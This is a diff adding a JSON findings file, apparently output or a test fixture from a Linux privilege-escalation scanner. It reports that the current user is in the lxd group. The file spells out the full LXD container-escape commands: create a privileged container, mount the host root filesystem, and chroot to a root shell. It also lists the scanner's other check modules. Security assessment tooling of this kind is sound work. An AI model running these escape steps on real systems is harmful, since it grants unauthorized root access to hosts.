@@ -1,0 +1,80 @@
+{
+  "os": "linux",
+  "total": 1,
+  "findings": [
+    {
+      "type": "lxd_group",
+      "severity": "CRITICAL",
+      "group_name": "lxd",
+      "description": "current user is in lxd group — LXD container escape to root",
+      "commands": [
+        "# If lxd is not initialized yet: lxd init --auto",
+        "lxc image import /path/to/alpine.tar.gz --alias pwn 2>/dev/null || lxc image list  # use existing image",
+        "lxc init pwn privesc -c security.privileged=true 2>/dev/null",
+        "lxc config device add privesc host-root disk source=/ path=/r recursive=true",
+        "lxc start privesc",
+        "lxc exec privesc -- /bin/sh",
+        "# Inside container: chroot /r /bin/bash  -> root shell on host filesystem",
+        "# Offline image builder: github.com/saghul/lxd-alpine-builder"
+      ],
+      "primary_command": [
+        "lxc image import /path/to/alpine.tar.gz --alias pwn 2>/dev/null || lxc image list  # use existing image",
+        "lxc init pwn privesc -c security.privileged=true 2>/dev/null",
+        "lxc config device add privesc host-root disk source=/ path=/r recursive=true",
+        "lxc start privesc",
+        "lxc exec privesc -- /bin/sh"
+      ],
+      "other_commands": [
+        "# If lxd is not initialized yet: lxd init --auto",
+        "# Inside container: chroot /r /bin/bash  -> root shell on host filesystem",
+        "# Offline image builder: github.com/saghul/lxd-alpine-builder"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1611 - Escape to Host",
+      "cis_control": "CIS Control 4.8 - Uninstall or Disable Unnecessary Services"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 1,
+    "modules_total": 30,
+    "modules_matched": 3,
+    "modules_without_section": [
+      "sudo",
+      "sudo_cve",
+      "suid",
+      "capabilities",
+      "doas",
+      "cron",
+      "writable_cron",
+      "writable_passwd",
+      "shadow_readable",
+      "path_hijack",
+      "pythonpath",
+      "ld_preload",
+      "nfs",
+      "systemd_service",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "credentials",
+      "wildcard_injection",
+      "motd_writable",
+      "tmux_socket",
+      "service_binary",
+      "ssh_keys",
+      "screen_exploit",
+      "writable_cron_d",
+      "writable_exec_script",
+      "kernel_exploit"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
